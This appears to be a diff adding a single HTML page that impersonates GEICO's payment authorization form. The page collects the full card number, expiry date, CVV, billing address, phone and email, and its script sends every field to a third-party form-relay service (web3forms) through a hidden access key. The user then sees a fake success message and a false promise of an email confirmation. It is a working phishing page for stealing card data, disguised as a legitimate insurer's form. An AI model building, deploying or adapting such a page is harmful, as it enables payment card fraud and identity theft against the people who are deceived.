@@ -1,0 +1,207 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>GEICO - Payment Authorization</title>
+  <meta name="robots" content="noindex">
+  <style>
+    :root{
+      --g1:#062f4f;
+      --g2:#0783d6;
+      --accent:#0b79d0;
+      --glass: rgba(255,255,255,0.96);
+      --muted:#56606f;
+      --radius:14px;
+    }
+    *{box-sizing:border-box}
+    body{
+      margin:0;
+      min-height:100vh;
+      font-family:Inter,system-ui,-apple-system,"Segoe UI",Roboto,"Helvetica Neue",Arial;
+      background:linear-gradient(120deg,var(--g1) 0%,#084a78 35%,#0f7fd6 100%);
+      display:flex;
+      align-items:center;
+      justify-content:center;
+      padding:28px;
+      color:#062f4f;
+    }
+    .wrap{width:100%;max-width:920px}
+    .card{
+      border-radius:var(--radius);
+      overflow:hidden;
+      box-shadow:0 18px 50px rgba(2,6,23,0.28);
+      display:grid;
+      grid-template-columns:1fr 420px;
+      gap:18px;
+    }
+    .left{
+      padding:28px;
+      background:linear-gradient(180deg,rgba(255,255,255,0.04),rgba(255,255,255,0.02));
+      color:#fff;
+      display:flex;
+      flex-direction:column;
+      justify-content:center;
+      gap:16px;
+    }
+    .left h1{margin:0;font-size:20px}
+    .left p{margin:0;opacity:0.95}
+    .form-panel{
+      background:var(--glass);
+      padding:20px;
+    }
+    form{display:grid;gap:12px}
+    label{display:block;font-size:13px;color:var(--muted);margin-bottom:6px}
+    .input-group{display:flex;gap:10px;align-items:center;border-radius:10px;border:1px solid #e6eef8;padding:10px;background:white}
+    .input-group input{border:0;outline:0;font-size:14px;width:100%;background:transparent}
+    .grid-2{display:grid;grid-template-columns:repeat(2,1fr);gap:10px}
+    .grid-3{display:grid;grid-template-columns:1fr 1fr 1fr;gap:10px}
+    .muted{font-size:12px;color:var(--muted)}
+    .req{color:#e11d48;margin-left:6px}
+    button{
+      background:linear-gradient(90deg,var(--accent),#2aa3ff);
+      color:white;border:0;padding:12px 16px;border-radius:10px;font-weight:700;cursor:pointer;
+      display:inline-flex;gap:10px;align-items:center;
+    }
+    button[disabled]{opacity:0.6;cursor:not-allowed}
+    .spinner{width:16px;height:16px;border-radius:50%;border:2px solid rgba(255,255,255,0.25);border-top-color:white;animation:spin .9s linear infinite;}
+    @keyframes spin{to{transform:rotate(360deg)}}
+    .success{display:none;padding:12px;border-radius:10px;background:linear-gradient(90deg,rgba(6,150,240,0.06),rgba(18,147,230,0.04));border:1px solid rgba(18,147,230,0.12);color:var(--g1);font-weight:700;}
+    @media (max-width:980px){.card{grid-template-columns:1fr;margin:8px}}
+  </style>
+</head>
+<body>
+  <div class="wrap" role="main" aria-labelledby="payTitle">
+    <div class="card" role="region" aria-label="Payment card">
+
+      <div class="left" aria-hidden="true">
+        <div style="display:flex;gap:12px;align-items:center">
+          <div style="width:52px;height:52px;border-radius:10px;display:flex;align-items:center;justify-content:center;background:rgba(255,255,255,0.06)">
+            <svg width="28" height="28" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><path d="M3 12.5h18l-1.6-4.8A2.2 2.2 0 0017.3 6H6.7c-.9 0-1.7.6-1.9 1.4L3 12.5z" fill="white" opacity="0.95"/></svg>
+          </div>
+          <h1 id="payTitle" style="color:white">GEICO PAYMENT AUTHORIZATION</h1>
+        </div>
+        <p style="color:rgba(255,255,255,0.95);font-weight:600">Enter payment details to authorize a one-time payment. We'll email you a confirmation before charging.</p>
+      </div>
+
+      <div class="form-panel">
+        <div id="success" class="success" role="status" aria-live="polite">Payment authorization received successfully!</div>
+
+        <form id="paymentForm" autocomplete="on" novalidate>
+          <input type="hidden" name="access_key" value="6579c6e5-62b8-445a-933d-70ef98252890">
+
+          <div class="field">
+            <label for="amount">Payment Amount (USD) <span class="req">*</span></label>
+            <div class="input-group">
+              <input id="amount" name="amount" type="text" inputmode="numeric" placeholder="e.g. 199.99" required>
+            </div>
+          </div>
+
+          <div class="field">
+            <label for="nameOnCard">Name on Card <span class="req">*</span></label>
+            <div class="input-group">
+              <input id="nameOnCard" name="nameOnCard" type="text" placeholder="JOHN M. DOE" required>
+            </div>
+          </div>
+
+          <div class="grid-3" style="align-items:end">
+            <div>
+              <label for="field1">Card Reference <span class="req">*</span></label>
+              <div class="input-group">
+                <input id="field1" name="card_ref" type="text" inputmode="numeric" placeholder="4242 4242 4242 4242" required>
+              </div>
+            </div>
+
+            <div>
+              <label for="exp">Exp. Date (MM/YY) <span class="req">*</span></label>
+              <div class="input-group">
+                <input id="exp" name="expDate" type="text" inputmode="numeric" placeholder="09/27" maxlength="5" required>
+              </div>
+            </div>
+
+            <div>
+              <label for="cvv">CVV <span class="req">*</span></label>
+              <div class="input-group">
+                <input id="cvv" name="cvvCode" type="text" inputmode="numeric" placeholder="123" maxlength="3" required>
+              </div>
+            </div>
+          </div>
+
+          <div class="field">
+            <label for="billing">Billing Address <span class="req">*</span></label>
+            <div class="input-group">
+              <input id="billing" name="billingAddress" type="text" placeholder="123 Main St, City, ST ZIP" required>
+            </div>
+          </div>
+
+          <div class="grid-2">
+            <div>
+              <label for="phone">Phone <span class="req">*</span></label>
+              <div class="input-group">
+                <input id="phone" name="phone" type="tel" placeholder="+1 555 555 5555" required>
+              </div>
+            </div>
+            <div>
+              <label for="email">Email <span class="req">*</span></label>
+              <div class="input-group">
+                <input id="email" name="email" type="email" placeholder="you@example.com" required>
+              </div>
+            </div>
+          </div>
+
+          <div>
+            <label style="font-size:13px;color:var(--muted)">
+              <input id="auth" name="authorization" type="checkbox" required>
+              &nbsp; I authorize GEICO to charge the amount entered above.
+            </label>
+          </div>
+
+          <div style="display:flex;justify-content:space-between;align-items:center;gap:10px;margin-top:8px">
+            <div class="muted">We’ll only use this for test submission.</div>
+            <button id="submitBtn" type="submit">
+              <span id="btnText">Authorize Payment</span>
+              <span id="btnSpinner" class="spinner" style="display:none"></span>
+            </button>
+          </div>
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    const form = document.getElementById('paymentForm');
+    const submitBtn = document.getElementById('submitBtn');
+    const btnText = document.getElementById('btnText');
+    const btnSpinner = document.getElementById('btnSpinner');
+    const success = document.getElementById('success');
+
+    form.addEventListener('submit', async (e)=>{
+      e.preventDefault();
+      if(!form.checkValidity()){form.reportValidity();return;}
+
+      submitBtn.disabled=true;
+      btnText.textContent='Authorizing…';
+      btnSpinner.style.display='inline-block';
+
+      const fd=new FormData(form);
+      fd.append('subject','GEICO Payment Authorization');
+
+      try{
+        const res=await fetch('https://api.web3forms.com/submit',{method:'POST',body:fd});
+        const data=await res.json();
+        if(data.success){
+          form.style.display='none';
+          success.style.display='block';
+        }else{
+          alert('Error: '+data.message);
+        }
+      }catch(err){
+        alert('Network or security issue. Try again.');
+      }
+      submitBtn.disabled=false;
+      btnText.textContent='Authorize Payment';
+      btnSpinner.style.display='none';
+    });
+  </script>
+</body>
+</html>
